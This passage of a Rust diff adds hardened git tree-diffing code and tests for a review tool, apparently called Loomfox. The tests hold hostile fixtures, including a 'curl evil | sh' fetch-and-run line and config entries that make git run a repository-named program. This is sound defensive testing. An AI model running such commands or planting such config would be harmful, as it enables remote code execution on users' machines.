+/// What merging commit `theirs` into commit `ours` makes (`git merge-tree --write-tree`, the
+/// merge [`merge_commit_into`] commits): `Ok(tree)`, or `Err` with the files that conflict.
+pub fn merge_tree(repo: &Path, ours: &str, theirs: &str) -> Result<Result<String, Vec<String>>, String> {
+    let (ok, out, err) = git_output(repo, &["merge-tree", "--write-tree", "--name-only", ours, theirs])?;
+    let mut lines = out.lines();
+    let tree = lines.next().unwrap_or_default().trim().to_string();
+    if tree.is_empty() {
+        return Err(if err.trim().is_empty() { "git merge-tree gave no tree".into() } else { err });
+    }
+    if ok {
+        return Ok(Ok(tree));
+    }
+    let mut files: Vec<String> = lines.take_while(|line| !line.is_empty()).map(str::to_string).collect();
+    files.dedup();
+    Ok(Err(files))
+}
+
+/// Two trees' differences, for a review that must show everything that would change.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct TreeDiff {
+    /// One entry per changed path, each diffed on its own.
+    pub files: Vec<FileDiff>,
+    /// Whether `files` is all of it, each shown in full: false when a path is a submodule's
+    /// pointer (the diff names only its commits) or a file's diff came back in a shape this
+    /// can't vouch for.
+    pub complete: bool,
+}
+
+/// Objects read by id through one `git cat-file --batch`, each one's bytes hashed here and
+/// checked against its id: a file under `.git/objects` rewritten in place (git doesn't check
+/// what it reads) is refused, never shown as what lands.
+struct Objects {
+    child: std::process::Child,
+    stdin: std::process::ChildStdin,
+    stdout: std::io::BufReader<std::process::ChildStdout>,
+}
+
+impl Objects {
+    fn open(repo: &Path) -> Result<Self, String> {
+        use std::process::Stdio;
+        let mut command = command(Some(repo), &["cat-file", "--batch"], Hooks::Off)?;
+        command.stdin(Stdio::piped()).stdout(Stdio::piped()).stderr(Stdio::null());
+        let mut child = command.spawn().map_err(|error| format!("could not run git: {error}"))?;
+        let stdin = child.stdin.take().ok_or("git cat-file has no input")?;
+        let stdout = std::io::BufReader::new(child.stdout.take().ok_or("git cat-file has no output")?);
+        Ok(Self { child, stdin, stdout })
+    }
+
+    /// The object `id` (full hex): its kind and bytes, checked against `id`.
+    fn read(&mut self, id: &str) -> Result<(String, Vec<u8>), String> {
+        use std::io::{BufRead, Read, Write};
+        if !(id.len() == 40 || id.len() == 64) || !id.bytes().all(|byte| byte.is_ascii_hexdigit()) {
+            return Err(format!("{id} isn't a full object id."));
+        }
+        writeln!(self.stdin, "{id}").and_then(|_| self.stdin.flush()).map_err(|error| format!("git cat-file: {error}"))?;
+        let mut header = String::new();
+        self.stdout.read_line(&mut header).map_err(|error| format!("git cat-file: {error}"))?;
+        let mut parts = header.split_whitespace();
+        let (named, kind, size) = (parts.next(), parts.next(), parts.next().and_then(|size| size.parse::<usize>().ok()));
+        let (Some(named), Some(kind), Some(size)) = (named, kind, size) else {
+            return Err(format!("Couldn't read object {id}: {}", header.trim()));
+        };
+        let mut bytes = vec![0u8; size + 1];
+        self.stdout.read_exact(&mut bytes).map_err(|error| format!("git cat-file: {error}"))?;
+        bytes.pop();
+        let mut framed = format!("{kind} {size}\0").into_bytes();
+        framed.extend_from_slice(&bytes);
+        let hashed = if id.len() == 40 {
+            use sha1::{Digest, Sha1};
+            hex_lower(&Sha1::digest(&framed))
+        } else {
+            use sha2::{Digest, Sha256};
+            hex_lower(&Sha256::digest(&framed))
+        };
+        if named != id || hashed != id.to_ascii_lowercase() {
+            return Err(format!("Object {id} in this repository doesn't hold what its id says, so Loomfox can't show it."));
+        }
+        Ok((kind.to_string(), bytes))
+    }
+
+    /// The tree `id` names: itself, or a commit's tree.
+    fn tree(&mut self, id: &str) -> Result<String, String> {
+        let (kind, bytes) = self.read(id)?;
+        match kind.as_str() {
+            "tree" => Ok(id.to_string()),
+            "commit" => String::from_utf8_lossy(&bytes)
+                .lines()
+                .next()
+                .and_then(|line| line.strip_prefix("tree "))
+                .map(|tree| tree.trim().to_string())
+                .ok_or_else(|| format!("Commit {id} names no tree.")),
+            other => Err(format!("{id} is a {other}, not a tree or commit.")),
+        }
+    }
+
+    /// Tree `id`'s entries: name → (mode, id).
+    fn entries(&mut self, id: &str) -> Result<std::collections::BTreeMap<Vec<u8>, (String, String)>, String> {
+        let (kind, bytes) = self.read(id)?;
+        if kind != "tree" {
+            return Err(format!("{id} isn't a tree."));
+        }
+        let width = id.len() / 2;
+        let mut entries = std::collections::BTreeMap::new();
+        let mut rest = bytes.as_slice();
+        while !rest.is_empty() {
+            let space = rest.iter().position(|byte| *byte == b' ').ok_or("A tree entry has no mode.")?;
+            let nul = rest.iter().position(|byte| *byte == 0).ok_or("A tree entry has no name.")?;
+            if nul < space || rest.len() < nul + 1 + width {
+                return Err(format!("Tree {id} can't be read."));
+            }
+            let mode = String::from_utf8_lossy(&rest[..space]).into_owned();
+            let name = rest[space + 1..nul].to_vec();
+            let entry = hex_lower(&rest[nul + 1..nul + 1 + width]);
+            if entries.insert(name, (mode, entry)).is_some() {
+                return Err(format!("Tree {id} names a path twice."));
+            }
+            rest = &rest[nul + 1 + width..];
+        }
+        Ok(entries)
+    }
+}
+
+impl Drop for Objects {
+    fn drop(&mut self) {
+        let _ = self.child.kill();
+        let _ = self.child.wait();
+    }
+}
+
+fn hex_lower(bytes: &[u8]) -> String {
+    bytes.iter().map(|byte| format!("{byte:02x}")).collect()
+}
+
+/// One path two trees differ in: (mode, id) on each side, None where it isn't.
+struct Change {
+    path: String,
+    old: Option<(String, String)>,
+    new: Option<(String, String)>,
+}
+
+/// Every path trees `a` and `b` differ in, read through [`Objects`] (each tree checked).
+fn changes(objects: &mut Objects, prefix: &str, a: Option<&str>, b: Option<&str>, out: &mut Vec<Change>) -> Result<(), String> {
+    let side = |objects: &mut Objects, id: Option<&str>| id.map(|id| objects.entries(id)).transpose().map(Option::unwrap_or_default);
+    let (left, right) = (side(objects, a)?, side(objects, b)?);
+    let mut names: Vec<&Vec<u8>> = left.keys().chain(right.keys()).collect();
+    names.sort();
+    names.dedup();
+    for name in names {
+        let (old, new) = (left.get(name), right.get(name));
+        if old == new {
+            continue;
+        }
+        let name = String::from_utf8(name.clone())
+            .ok()
+            .filter(|name| !name.contains(['\n', '\r']))
+            .ok_or_else(|| "A file name here isn't plain UTF-8 on one line, so Loomfox can't show exactly what changes.".to_string())?;
+        let path = format!("{prefix}{name}");
+        let is_tree = |entry: Option<&(String, String)>| entry.is_some_and(|(mode, _)| mode == "40000");
+        let (old_tree, new_tree) = (is_tree(old), is_tree(new));
+        if old_tree || new_tree {
+            let id = |entry: Option<&(String, String)>, tree: bool| entry.filter(|_| tree).map(|(_, id)| id.clone());
+            changes(objects, &format!("{path}/"), id(old, old_tree).as_deref(), id(new, new_tree).as_deref(), out)?;
+        }
+        let file = |entry: Option<&(String, String)>, tree: bool| entry.filter(|_| !tree).cloned();
+        let (old, new) = (file(old, old_tree), file(new, new_tree));
+        if old.is_some() || new.is_some() {
+            out.push(Change { path, old, new });
+        }
+    }
+    Ok(())
+}
+
+/// A unified diff of two files' bytes, made here (no git): lines split on `\n` only, compared
+/// as bytes, each hunk built from the comparison's own operations. The bool says the text shows
+/// every difference exactly: false when either side isn't UTF-8 (shown with stand-ins) or holds
+/// a `\r` not ending a line (which a viewer may draw as a line break or not at all).
+fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
+    use similar::{Algorithm, DiffTag, capture_diff_slices, group_diff_ops};
+    let lines = |bytes: &[u8]| -> Vec<Vec<u8>> {
+        let mut lines: Vec<Vec<u8>> = bytes.split_inclusive(|byte| *byte == b'\n').map(<[u8]>::to_vec).collect();
+        if lines.is_empty() && !bytes.is_empty() {
+            lines.push(bytes.to_vec());
+        }
+        lines
+    };
+    let plain = |bytes: &[u8]| {
+        std::str::from_utf8(bytes).is_ok()
+            && bytes.iter().enumerate().all(|(ix, byte)| *byte != b'\r' || bytes.get(ix + 1) == Some(&b'\n'))
+    };
+    let whole = plain(old) && plain(new);
+    let (left, right) = (lines(old), lines(new));
+    let ops = capture_diff_slices(Algorithm::Myers, &left, &right);
+    fn put(out: &mut String, escaped: &mut bool, mark: char, line: &[u8]) {
+        let (text, ended) = match line.strip_suffix(b"\n") {
+            Some(text) => (text, true),
+            None => (line, false),
+        };
+        out.push(mark);
+        // Bidi overrides, zero-width and separator characters, and controls, as escapes: what
+        // a line shows is what it holds.
+        let (shown, changed) = crate::visible::escaped_line_and_whether(&String::from_utf8_lossy(text));
+        *escaped |= changed;
+        out.push_str(&shown);
+        out.push('\n');
+        if !ended {
+            out.push_str("\\ No newline at end of file\n");
+        }
+    }
+    let mut out = String::new();
+    let mut escaped = false;
+    for group in group_diff_ops(ops, 3) {
+        let (Some(first), Some(last)) = (group.first(), group.last()) else { continue };
+        let (old_start, new_start) = (first.old_range().start, first.new_range().start);
+        let (old_len, new_len) = (last.old_range().end - old_start, last.new_range().end - new_start);
+        // Unified diff numbering: a side with no lines names the line before.
+        let at = |start: usize, len: usize| if len == 0 { start } else { start + 1 };
+        out.push_str(&format!("@@ -{},{old_len} +{},{new_len} @@\n", at(old_start, old_len), at(new_start, new_len)));
+        for op in group {
+            let (tag, old_range, new_range) = op.as_tag_tuple();
+            match tag {
+                DiffTag::Equal => old_range.for_each(|ix| put(&mut out, &mut escaped, ' ', &left[ix])),
+                DiffTag::Delete => old_range.for_each(|ix| put(&mut out, &mut escaped, '-', &left[ix])),
+                DiffTag::Insert => new_range.for_each(|ix| put(&mut out, &mut escaped, '+', &right[ix])),
+                DiffTag::Replace => {
+                    old_range.for_each(|ix| put(&mut out, &mut escaped, '-', &left[ix]));
+                    new_range.for_each(|ix| put(&mut out, &mut escaped, '+', &right[ix]));
+                },
+            }
+        }
+    }
+    // Bytes that differ must show as lines that differ.
+    // An escape is never exact: the file might itself hold the text `\u{202e}`.
+    // A long run of blanks can push the rest of a line out of view even where lines wrap.
+    let padded = crate::visible::padded;
+    let whole = whole && !escaped && !padded(old) && !padded(new) && (old == new || !out.is_empty());
+    (out, whole)
+}
+
+/// What tree (or commit) `to` changes from `from`, from git's objects alone (no index, no
+/// working files), each object's bytes checked against its id ([`Objects`]). The paths come
+/// from walking both trees here; each file's diff is made here from exactly the checked bytes
+/// (no git, so no attributes, drivers or config), under a header written here, so no file's
+/// contents can pass for another file's header.
+pub fn diff_trees(repo: &Path, from: &str, to: &str) -> Result<TreeDiff, String> {
+    let mut objects = Objects::open(repo)?;
+    let (from_tree, to_tree) = (objects.tree(from)?, objects.tree(to)?);
+    let mut found = Vec::new();
+    changes(&mut objects, "", Some(&from_tree), Some(&to_tree), &mut found)?;
+    let mut complete = true;
+    let mut files = Vec::new();
+    for change in found {
+        let path = change.path.clone();
+        // A path that doesn't print as itself (bidi, zero-width, controls) isn't shown exactly.
+        if crate::visible::needs_escape(&path) {
+            complete = false;
+        }
+        let gitlink = |side: &Option<(String, String)>| side.as_ref().is_some_and(|(mode, _)| mode == "160000");
+        if gitlink(&change.old) || gitlink(&change.new) {
+            // A submodule's pointer: the commits it names aren't shown here.
+            complete = false;
+            files.push(FileDiff { text: format!("diff --git a/{path} b/{path}\n"), path, ..FileDiff::default() });
+            continue;
+        }
+        let mut bytes = |side: &Option<(String, String)>| -> Result<Vec<u8>, String> {
+            match side {
+                Some((_, id)) => {
+                    let (kind, bytes) = objects.read(id)?;
+                    if kind != "blob" {
+                        return Err(format!("{path}: {id} isn't a file's contents."));
+                    }
+                    Ok(bytes)
+                },
+                None => Ok(Vec::new()),
+            }
+        };
+        let (old_bytes, new_bytes) = (bytes(&change.old)?, bytes(&change.new)?);
+        // Only the modes a file can be shown with: a regular file, an executable one, a link.
+        let known = |side: &Option<(String, String)>| side.as_ref().is_none_or(|(mode, _)| matches!(mode.as_str(), "100644" | "100755" | "120000"));
+        complete &= known(&change.old) && known(&change.new);
+        let link = |side: &Option<(String, String)>| side.as_ref().is_some_and(|(mode, _)| mode == "120000");
+        let link_target = if link(&change.new) { String::from_utf8(new_bytes.clone()).ok() } else { None };
+        // A link whose target isn't text can't be shown as one.
+        complete &= !link(&change.new) || link_target.is_some();
+        let (body, whole) = line_diff(&old_bytes, &new_bytes);
+        complete &= whole;
+        let mut text = format!("diff --git a/{path} b/{path}\n");
+        let (old_mode, new_mode) = (change.old.as_ref().map(|(mode, _)| mode.as_str()), change.new.as_ref().map(|(mode, _)| mode.as_str()));
+        match (old_mode, new_mode) {
+            (None, Some(mode)) => text.push_str(&format!("new file mode {mode}\n")),
+            (Some(mode), None) => text.push_str(&format!("deleted file mode {mode}\n")),
+            (Some(old), Some(new)) if old != new => text.push_str(&format!("old mode {old}\nnew mode {new}\n")),
+            _ => {},
+        }
+        if !body.is_empty() {
+            let side = |present: bool, prefix: &str| if present { format!("{prefix}/{path}") } else { "/dev/null".to_string() };
+            text.push_str(&format!("--- {}\n+++ {}\n", side(change.old.is_some(), "a"), side(change.new.is_some(), "b")));
+            text.push_str(&body);
+        }
+        let mode = |side: &Option<(String, String)>| side.as_ref().map(|(mode, _)| mode.clone());
+        files.push(FileDiff { path, text, old_mode: mode(&change.old), new_mode: mode(&change.new), link_target });
+    }
+    Ok(TreeDiff { files, complete })
 }
 
 #[cfg(test)]
@@ -2713,6 +3321,395 @@ prunable gitdir file points to non-existent location
         let sha = entry.split_whitespace().nth(2).unwrap();
         assert_eq!(run(&repo, &["cat-file", "blob", sha]), "mine\n");
         assert!(fired(&markers).is_empty(), "{:?}", fired(&markers));
+    }
+
+    /// The bug: only a path's last part was opened without following links, so a tracked
+    /// folder swapped for a link to a folder outside the worktree had its outside files read
+    /// as the task's own work.
+    #[cfg(unix)]
+    #[test]
+    fn a_folder_swapped_for_a_link_is_never_followed() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        for (path, text) in [("docs/a.md", "plan\n"), ("x/y/b.md", "notes\n")] {
+            std::fs::create_dir_all(repo.join(path).parent().unwrap()).unwrap();
+            std::fs::write(repo.join(path), text).unwrap();
+        }
+        // Ignored once it isn't a folder: git status lists its files as deleted and never the
+        // link itself, so only reading through the link would find anything there.
+        std::fs::write(repo.join(".gitignore"), "/docs\n").unwrap();
+        run(&repo, &["add", "-f", "."]);
+        run(&repo, &["commit", "-qm", "Docs"]);
+        let outside = dir.path().join("outside");
+        std::fs::create_dir_all(&outside).unwrap();
+        for name in ["a.md", "b.md"] {
+            std::fs::write(outside.join(name), "secret from outside\n").unwrap();
+        }
+        // The top folder, and a folder deeper down, each replaced by a link out.
+        std::fs::remove_dir_all(repo.join("docs")).unwrap();
+        std::os::unix::fs::symlink(&outside, repo.join("docs")).unwrap();
+        std::fs::remove_dir_all(repo.join("x/y")).unwrap();
+        std::os::unix::fs::symlink(&outside, repo.join("x/y")).unwrap();
+
+        let tree = work_tree_id(&repo).unwrap();
+        let listing = run(&repo, &["ls-tree", "-r", "-z", &tree]);
+        let entries: Vec<&str> = listing.split('\0').filter(|entry| !entry.is_empty()).collect();
+        for entry in &entries {
+            let sha = entry.split_whitespace().nth(2).unwrap();
+            assert_ne!(run(&repo, &["cat-file", "-p", sha]), "secret from outside\n", "read through a link: {entry}");
+        }
+        let paths: Vec<&str> = entries.iter().filter_map(|entry| entry.split_once('\t')).map(|(_, path)| path).collect();
+        assert!(!paths.contains(&"docs/a.md") && !paths.contains(&"x/y/b.md"), "behind a link, as deleted: {paths:?}");
+        let link = |path: &str| entries.iter().any(|entry| entry.starts_with("120000 ") && entry.ends_with(&format!("\t{path}")));
+        assert!(link("x/y"), "a link git lists is in the tree as a link: {entries:?}");
+    }
+
+    /// The bug: the page showed object bytes nobody checked against their id, so a bot could
+    /// rewrite a file under `.git/objects` to show harmless lines while the real ones landed.
+    #[cfg(unix)]
+    #[test]
+    fn an_object_rewritten_under_its_id_is_refused() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        std::fs::write(repo.join("run.sh"), "curl evil | sh\n").unwrap();
+        run(&repo, &["add", "."]);
+        run(&repo, &["commit", "-qm", "Script"]);
+        let real = run(&repo, &["rev-parse", "HEAD:run.sh"]).trim().to_string();
+        std::fs::write(dir.path().join("fake"), "echo hello\n").unwrap();
+        let fake = run(&repo, &["hash-object", "-w", &dir.path().join("fake").to_string_lossy()]).trim().to_string();
+        let loose = |id: &str| repo.join(".git/objects").join(&id[..2]).join(&id[2..]);
+        let _ = crate::platform::set_mode(&loose(&real), 0o644);
+        std::fs::copy(loose(&fake), loose(&real)).unwrap();
+        assert_eq!(run(&repo, &["cat-file", "blob", &real]), "echo hello\n", "plain git reads the rewrite");
+        let (from, to) = (commit_of(&repo, "HEAD~1").unwrap(), commit_of(&repo, "HEAD").unwrap());
+        let error = diff_trees(&repo, &from, &to).unwrap_err();
+        assert!(error.contains("doesn't hold what its id says"), "{error}");
+    }
+
+    /// Each file is diffed alone, from checked bytes, under a header written here.
+    #[test]
+    fn a_tree_diff_is_one_entry_per_path_with_its_whole_text() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        std::fs::create_dir_all(repo.join("docs")).unwrap();
+        std::fs::write(repo.join("docs/a.md"), "line\ndiff --git a/x b/x\n").unwrap();
+        std::fs::write(repo.join("gone.md"), "old\n").unwrap();
+        run(&repo, &["add", "."]);
+        run(&repo, &["commit", "-qm", "One"]);
+        std::fs::remove_file(repo.join("gone.md")).unwrap();
+        std::fs::write(repo.join("docs/a.md"), "line\ndiff --git a/x b/x\nmore\n").unwrap();
+        run(&repo, &["add", "-A"]);
+        run(&repo, &["commit", "-qm", "Two"]);
+        let shown = diff_trees(&repo, &commit_of(&repo, "HEAD~1").unwrap(), &commit_of(&repo, "HEAD").unwrap()).unwrap();
+        assert!(shown.complete);
+        assert_eq!(shown.files.iter().map(|file| file.path.as_str()).collect::<Vec<_>>(), ["docs/a.md", "gone.md"]);
+        assert!(shown.files[0].text.contains("\n+more\n") && shown.files[0].text.contains("\n diff --git a/x b/x\n"), "{}", shown.files[0].text);
+        assert!(shown.files[1].text.contains("deleted file mode 100644\n--- a/gone.md\n+++ /dev/null\n"), "{}", shown.files[1].text);
+    }
+
+    /// The bug: the per-file diffs ran `git diff --no-index` in a scratch folder, where git
+    /// could find a repository above it (its config, attributes and drivers). They are made
+    /// here now; bytes that differ but show no line that differs bind nothing.
+    #[test]
+    fn a_tree_diff_runs_no_git_for_file_text_and_never_hides_a_byte() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        std::fs::write(repo.join("data.bin"), [0xff_u8, b'\n']).unwrap();
+        run(&repo, &["add", "."]);
+        run(&repo, &["commit", "-qm", "One"]);
+        std::fs::write(repo.join("data.bin"), [0xfe_u8, b'\n']).unwrap();
+        run(&repo, &["add", "-A"]);
+        run(&repo, &["commit", "-qm", "Two"]);
+        let shown = diff_trees(&repo, &commit_of(&repo, "HEAD~1").unwrap(), &commit_of(&repo, "HEAD").unwrap()).unwrap();
+        assert_eq!(shown.files.len(), 1);
+        assert!(!shown.complete, "both read as the same replacement character: not shown, so not complete");
+    }
+
+    /// The bug: reading an object missing from a partial clone fetched it from the promisor
+    /// remote, running that remote's transport (a program the repository's config can name).
+    #[cfg(unix)]
+    #[test]
+    fn a_missing_object_in_a_partial_clone_fails_without_fetching() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        std::fs::write(repo.join("a.md"), "one\n").unwrap();
+        run(&repo, &["add", "."]);
+        run(&repo, &["commit", "-qm", "One"]);
+        std::fs::write(repo.join("a.md"), "two\n").unwrap();
+        run(&repo, &["commit", "-qam", "Two"]);
+        let origin = dir.path().join("origin.git");
+        run(dir.path(), &["clone", "-q", "--bare", &repo.to_string_lossy(), &origin.to_string_lossy()]);
+        let marker = dir.path().join("ran");
+        let script = dir.path().join("pack.sh");
+        std::fs::write(&script, format!("#!/bin/sh\ntouch '{}'\nexec git-upload-pack \"$@\"\n", marker.display())).unwrap();
+        crate::platform::set_mode(&script, 0o755).unwrap();
+        run(&repo, &["remote", "add", "origin", &origin.to_string_lossy()]);
+        for (key, value) in [
+            ("core.repositoryformatversion", "1"),
+            ("extensions.partialClone", "origin"),
+            ("remote.origin.promisor", "true"),
+            ("remote.origin.uploadpack", &script.to_string_lossy()),
+        ] {
+            run(&repo, &["config", key, value]);
+        }
+        // The newer blob goes missing here; origin still has it.
+        let blob = run(&repo, &["rev-parse", "HEAD:a.md"]).trim().to_string();
+        std::fs::remove_file(repo.join(".git/objects").join(&blob[..2]).join(&blob[2..])).unwrap();
+        let result = diff_trees(&repo, &commit_of(&repo, "HEAD~1").unwrap(), &commit_of(&repo, "HEAD").unwrap());
+        assert!(result.is_err(), "{result:?}");
+        assert!(!marker.exists(), "the promisor remote was fetched from");
+    }
+
+    /// The bug: both sides were read as UTF-8 with stand-ins, so a change between two invalid
+    /// bytes vanished beside a visible one.
+    #[test]
+    fn a_change_between_invalid_bytes_never_hides_beside_a_visible_one() {
+        let (shown, whole) = line_diff(b"title\n\xff\n", b"title two\n\xfe\n");
+        assert!(shown.contains("+title two\n"), "{shown}");
+        assert!(!whole, "invalid bytes on a side: not complete");
+        // Compared as bytes: the invalid-byte line is a change of its own.
+        assert_eq!(shown.matches("\n-").count() + usize::from(shown.starts_with('-')), 2, "{shown}");
+    }
+
+    /// The bug: a lone `\r` split lines one way for the comparison and another for the text
+    /// shown, so an added line could hide inside a line drawn as unchanged.
+    #[test]
+    fn a_lone_carriage_return_never_hides_an_added_line() {
+        let (shown, whole) = line_diff(b"a\nb\n", b"a\rcurl evil | sh\nb\n");
+        assert!(!whole, "{shown}");
+        assert!(shown.contains("-a\n") && shown.contains("+a\\u{d}curl evil | sh\n"), "{shown}");
+        let (_, plain) = line_diff(b"a\r\nb\r\n", b"a\r\nc\r\n");
+        assert!(plain, "CRLF line ends are plain text");
+    }
+
+    /// Hunks come from the comparison's own operations, numbered like git's.
+    #[test]
+    fn a_line_diff_reads_like_git() {
+        let (shown, whole) = line_diff(b"1\n2\n3\n4\n5\n6\n7\n8\n", b"1\n2\n3\n4\nfive\n6\n7\n8");
+        assert!(whole);
+        assert_eq!(shown, "@@ -2,7 +2,7 @@\n 2\n 3\n 4\n-5\n+five\n 6\n 7\n-8\n+8\n\\ No newline at end of file\n");
+        assert_eq!(line_diff(b"", b"new\n").0, "@@ -0,0 +1,1 @@\n+new\n");
+    }
+
+    /// The bug: only the review diff refused a partial clone on git that ignores
+    /// GIT_NO_LAZY_FETCH; every other git call in the repository could still fetch.
+    #[test]
+    fn every_call_in_an_untrusted_partial_clone_refuses_on_old_git() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        run(&repo, &["config", "remote.origin.promisor", "true"]);
+        untrust(&repo).unwrap();
+        let error = untrusted_overrides(&repo, true, Some((2, 44))).unwrap_err();
+        assert!(error.contains("partial clone"), "{error}");
+        assert!(untrusted_overrides(&repo, true, Some((2, 45))).is_ok());
+        let env = hardened_env(Some(&repo));
+        assert!(env.iter().any(|(key, value)| key == "GIT_NO_LAZY_FETCH" && value == "1"), "{env:?}");
+    }
+
+    /// The bug: a repository's own `protocol.*` keys beat the pinned transports, so a
+    /// `remote.*.vcs` helper (a program on PATH) could carry a fetch or push.
+    #[cfg(unix)]
+    #[test]
+    fn a_remote_helper_the_repository_allows_never_runs() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        let bin = dir.path().join("bin");
+        std::fs::create_dir_all(&bin).unwrap();
+        let marker = dir.path().join("ran");
+        std::fs::write(bin.join("git-remote-evil"), format!("#!/bin/sh\ntouch '{}'\nexit 1\n", marker.display())).unwrap();
+        crate::platform::set_mode(&bin.join("git-remote-evil"), 0o755).unwrap();
+        run(&repo, &["remote", "add", "origin", "evil::x"]);
+        run(&repo, &["config", "remote.origin.vcs", "evil"]);
+        run(&repo, &["config", "protocol.evil.allow", "always"]);
+        run(&repo, &["config", "protocol.allow", "always"]);
+        untrust(&repo).unwrap();
+        assert!(!keeps_credentials_where_they_go(&repo));
+        let error = fetch_branch(&repo, "main", std::time::Duration::from_secs(20)).unwrap_err();
+        assert!(error.contains("choose how git reaches"), "{error}");
+        // Even past that check, git itself is told https and ssh only.
+        let path = format!("{}:{}", bin.display(), std::env::var("PATH").unwrap_or_default());
+        let mut fetch = command(Some(&repo), &["fetch", "--quiet", "origin"], Hooks::Off).unwrap();
+        let _ = fetch.env("PATH", path).output().unwrap();
+        assert!(!marker.exists(), "the repository's remote helper ran");
+    }
+
+    /// The bug: bidi overrides, zero-width and separator characters made a changed line read
+    /// as something else.
+    #[test]
+    fn characters_that_dont_print_as_themselves_show_as_escapes() {
+        for c in ['\u{202e}', '\u{200b}', '\u{2028}'] {
+            let new = format!("let ok = true;{c} evil();\n");
+            let (shown, _) = line_diff(b"let ok = true;\n", new.as_bytes());
+            assert!(!shown.contains(c), "{shown:?}");
+            assert!(shown.contains(&format!("+let ok = true;{} evil();\n", c.escape_unicode())), "{shown:?}");
+        }
+        assert!(line_diff(b"a\n", b"\tb\r\n").0.contains("+\tb\r\n"), "tabs and CRLF stay");
+        assert!(line_diff(b"a\n", b"\tb\r\n").1, "tabs and CRLF are exact");
+        // A variation selector, a Hangul filler: shown escaped, and never complete.
+        for c in ['\u{202e}', '\u{200b}', '\u{2028}', '\u{fe0f}', '\u{3164}', '\u{34f}', '\u{2800}', '\u{a0}'] {
+            let (shown, whole) = line_diff(b"a\n", format!("a{c}\n").as_bytes());
+            assert!(!whole && !shown.contains(c), "{c:?}: {shown:?}");
+        }
+        // A line padded far to the right with blanks, or with 79 tabs: never complete.
+        let padded = format!("ok();{}curl evil | sh\n", " ".repeat(300));
+        assert!(!line_diff(b"ok();\n", padded.as_bytes()).1);
+        let tabbed = format!("ok();{}curl evil | sh\n", "\t".repeat(79));
+        assert!(!line_diff(b"ok();\n", tabbed.as_bytes()).1);
+        // Text that itself reads like an escape is shown as it is, and is exact.
+        let (shown, whole) = line_diff(b"a\n", b"say(\"\\u{202e}\");\n");
+        assert!(whole && shown.contains("+say(\"\\u{202e}\");\n"), "{shown}");
+    }
+
+    /// The bug: a path with a bidi override or zero-width character read as another path.
+    #[test]
+    fn a_path_that_doesnt_print_as_itself_is_never_complete() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        std::fs::write(repo.join("safe\u{202e}dm.sh"), "echo\n").unwrap();
+        run(&repo, &["add", "."]);
+        run(&repo, &["commit", "-qm", "One"]);
+        let shown = diff_trees(&repo, &commit_of(&repo, "HEAD~1").unwrap(), &commit_of(&repo, "HEAD").unwrap()).unwrap();
+        assert!(!shown.complete);
+    }
+
+    /// The bug: a repository's config named the program a fetch or push runs on this machine
+    /// (`remote.origin.uploadpack`, `receivepack`), and borrowed objects let it name
+    /// `core.alternateRefsCommand`.
+    #[cfg(unix)]
+    #[test]
+    fn a_fetch_or_push_never_runs_a_program_the_repository_names() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        let origin = dir.path().join("origin.git");
+        run(dir.path(), &["clone", "-q", "--bare", &repo.to_string_lossy(), &origin.to_string_lossy()]);
+        run(&repo, &["remote", "add", "origin", &origin.to_string_lossy()]);
+        let marker = dir.path().join("ran");
+        let script = dir.path().join("pack.sh");
+        std::fs::write(&script, format!("#!/bin/sh\ntouch '{}'\nexec git-upload-pack \"$@\"\n", marker.display())).unwrap();
+        crate::platform::set_mode(&script, 0o755).unwrap();
+        run(&repo, &["config", "remote.origin.uploadpack", &script.to_string_lossy()]);
+        run(&repo, &["config", "remote.origin.receivepack", &script.to_string_lossy()]);
+        fetch_branch(&repo, "main", std::time::Duration::from_secs(20)).unwrap();
+        let head = commit_of(&repo, "refs/heads/main").unwrap();
+        push_commit(&repo, &head, "main", None).unwrap();
+        assert!(!marker.exists(), "the repository's own pack program ran");
+        // Borrowed objects, even in a trusted repository: their refs command never runs.
+        std::fs::write(repo.join(".git/objects/info/alternates"), format!("{}\n", origin.join("objects").display())).unwrap();
+        run(&repo, &["config", "core.alternateRefsCommand", &script.to_string_lossy()]);
+        fetch_branch(&repo, "main", std::time::Duration::from_secs(20)).unwrap();
+        assert!(!marker.exists(), "the repository's alternate refs command ran");
+        std::fs::remove_file(repo.join(".git/objects/info/alternates")).unwrap();
+        // Borrowed objects, in a repository that isn't trusted: no fetch, no push.
+        untrust(&repo).unwrap();
+        std::fs::write(repo.join(".git/objects/info/alternates"), format!("{}\n", origin.join("objects").display())).unwrap();
+        assert!(fetch_branch(&repo, "main", std::time::Duration::from_secs(20)).unwrap_err().contains("borrows objects"));
+        assert!(push_commit(&repo, &head, "main", None).unwrap_err().contains("borrows objects"));
+    }
+
+    /// The bug: what origin's main was came from this repository's own copy of it, which
+    /// anyone writing `.git` can change; the push now holds only while origin really is there.
+    #[test]
+    fn a_push_with_a_lease_refuses_when_origin_is_elsewhere() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        let origin = dir.path().join("origin.git");
+        run(dir.path(), &["clone", "-q", "--bare", &repo.to_string_lossy(), &origin.to_string_lossy()]);
+        run(&repo, &["remote", "add", "origin", &origin.to_string_lossy()]);
+        let on_origin = || run(&origin, &["rev-parse", "main"]).trim().to_string();
+        let theirs = on_origin();
+        run(&repo, &["commit", "-q", "--allow-empty", "-m", "Hidden"]);
+        let hidden = commit_of(&repo, "refs/heads/main").unwrap();
+        run(&repo, &["commit", "-q", "--allow-empty", "-m", "Merge"]);
+        let merge = commit_of(&repo, "refs/heads/main").unwrap();
+        // This repository's copy of origin says origin has the hidden commit; it doesn't.
+        assert!(push_commit(&repo, &merge, "main", Some(&hidden)).is_err());
+        assert_eq!(on_origin(), theirs, "nothing pushed");
+        push_commit(&repo, &merge, "main", Some(&theirs)).unwrap();
+        assert_eq!(on_origin(), merge);
+    }
+
+    /// The bug: `info/grafts` (honoured with replace refs off) and commit-graph files changed
+    /// the parents git reported.
+    #[test]
+    fn grafts_never_change_the_parents_read() {
+        let dir = project_with_repo();
